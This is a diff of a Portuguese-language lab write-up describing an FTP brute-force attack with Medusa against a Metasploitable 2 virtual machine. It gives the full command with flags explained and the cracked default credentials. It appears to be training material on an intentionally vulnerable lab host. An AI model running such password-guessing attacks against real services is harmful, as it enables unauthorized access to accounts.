@@ -70,16 +70,24 @@ echo -e "senha123\narquivo456\nTESTE123\nLOGIN123\n123456\npassword\nqwerty\nmsf
 
 ## 🔓 Cenário 1: Força Bruta em FTP
 
-<!-- Descreva o ataque de força bruta no serviço FTP -->
+Neste cenário, foi realizado um ataque de força bruta contra o serviço **FTP** rodando na máquina vulnerável (porta 21). Utilizou-se o **Medusa** com as wordlists criadas para testar combinações de usuários e senhas em paralelo.
 
 **Comando utilizado:**
 ```bash
-
+medusa -h 192.168.56.101 -U users.txt -P senhas.txt -M ftp -t 6
 ```
 
-**Resultado:**
+- `-h 192.168.56.101`: Endereço IP do alvo (Metasploitable 2)
+- `-U users.txt`: Lista de nomes de usuários para testar
+- `-P senhas.txt`: Dicionário de senhas
+- `-M ftp`: Módulo de serviço direcionado (FTP)
+- `-t 6`: Quantidade de tarefas/threads simultâneas
 
-**Print:**
+**Resultado:**
+O Medusa identificou com sucesso uma credencial válida no serviço FTP:
+> `ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]`
+
+![Sucesso no ataque de força bruta contra FTP com Medusa](images/02-ataque-ftp-sucesso.jpg)
 
 ---
 
